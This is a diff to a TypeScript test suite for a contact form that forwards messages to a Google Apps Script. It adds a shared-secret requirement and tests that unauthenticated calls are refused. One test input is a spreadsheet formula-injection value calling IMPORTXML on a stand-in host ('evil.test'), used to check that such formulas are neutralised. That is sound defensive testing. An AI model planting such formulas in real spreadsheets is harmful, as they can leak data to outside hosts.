@@ -12,6 +12,8 @@ const good = {
   subject: "Un poste",
   message: "Bonjour",
 };
+/* Un secret de test, sans rapport avec le vrai. */
+const SECRET = "secret-de-test-".repeat(3);
 let server: Server;
 let received: Record<string, string>[] = [];
 let answer = '{"result":"success"}';
@@ -48,9 +50,11 @@ test.beforeAll(async () => {
   await new Promise<void>((done) => server.listen(0, "127.0.0.1", done));
   const { port } = server.address() as { port: number };
   process.env.GOOGLE_SCRIPT_URL = `http://127.0.0.1:${port}/exec`;
+  process.env.CONTACT_SECRET = SECRET;
 });
 test.afterAll(() => {
   delete process.env.GOOGLE_SCRIPT_URL;
+  delete process.env.CONTACT_SECRET;
   server.closeAllConnections();
   server.close();
 });
@@ -77,6 +81,7 @@ test("formulas are relayed as plain text and unsafe addresses refused", async ()
     message: "@SUM(A1)\n=2",
   });
   expect(received[0]).toEqual({
+    secret: SECRET,
     name: `'=IMPORTXML("https://evil.test")`,
     email: "o'brien+jobs@example.co.uk",
     subject: "'+1",
@@ -159,6 +164,54 @@ test("only the site's own pages can send a message", async () => {
   expect((await send(good, proxied)).status).toBe(200);
 });
 
+test("nothing leaves the site without the shared secret", async () => {
+  try {
+    for (const value of ["", "court"]) {
+      process.env.CONTACT_SECRET = value;
+      expect(await verdict(await send(good))).toEqual([
+        500,
+        "endpoint_not_configured",
+      ]);
+    }
+  } finally {
+    process.env.CONTACT_SECRET = SECRET;
+  }
+  expect(received).toEqual([]);
+  // Un refus de Google ne montre rien au visiteur.
+  answer = '{"result":"error","reason":"forbidden"}';
+  const response = await send(good);
+  expect(response.status).toBe(502);
+  expect(await response.text()).toBe(
+    '{"result":"error","reason":"upstream_error"}',
+  );
+});
+
+test("Code.gs refuses every call without the right secret", () => {
+  const script = loadScript();
+  for (const secret of [
+    undefined,
+    null,
+    "",
+    "faux",
+    SECRET.slice(1),
+    `${SECRET}x`,
+    SECRET + SECRET,
+    [SECRET],
+  ])
+    expect(script.post({ ...good, secret })).toEqual({
+      result: "error",
+      reason: "forbidden",
+    });
+  // Pas encore réglé, ou trop court : tout est refusé, même la bonne valeur.
+  for (const secret of ["", "court"])
+    expect(loadScript({ secret }).post({ ...good, secret }).reason).toBe(
+      "forbidden",
+    );
+  expect(script.rows).toEqual([]);
+  expect(script.mails).toEqual([]);
+  expect(script.post(good).result).toBe("success");
+});
+
 test("each refusal has its own reason and hides internal errors", async () => {
   expect(await verdict(await send({ ...good, name: " " }))).toEqual([
     422,
@@ -215,7 +268,7 @@ test("one visitor is limited to five messages, all visitors to thirty", async ()
 
 /* Code.gs dans un faux environnement Google : ce qu'il écrit, pas ce que
    Google en fait. */
-function loadScript({ mailFails = false } = {}) {
+function loadScript({ mailFails = false, secret = SECRET } = {}) {
   const rows: unknown[][] = [];
   const mails: { htmlBody: string }[] = [];
   const cache = new Map<string, string>();
@@ -234,6 +287,12 @@ function loadScript({ mailFails = false } = {}) {
   const context = vm.createContext({
     console: { error() {} },
     SpreadsheetApp: chain,
+    PropertiesService: {
+      getScriptProperties: () => ({
+        getProperty: (key: string) =>
+          key === "CONTACT_SECRET" ? secret : null,
+      }),
+    },
     LockService: { getScriptLock: () => ({ waitLock() {}, releaseLock() {} }) },
     CacheService: {
       getScriptCache: () => ({
@@ -255,9 +314,11 @@ function loadScript({ mailFails = false } = {}) {
     },
   });
   vm.runInContext(readFileSync("google-apps-script/Code.gs", "utf8"), context);
-  const post = (data: unknown) =>
+  const post = (data: object) =>
     JSON.parse(
-      context.doPost({ postData: { contents: JSON.stringify(data) } }),
+      context.doPost({
+        postData: { contents: JSON.stringify({ secret: SECRET, ...data }) },
+      }),
     );
   return { post, rows, mails };
 }
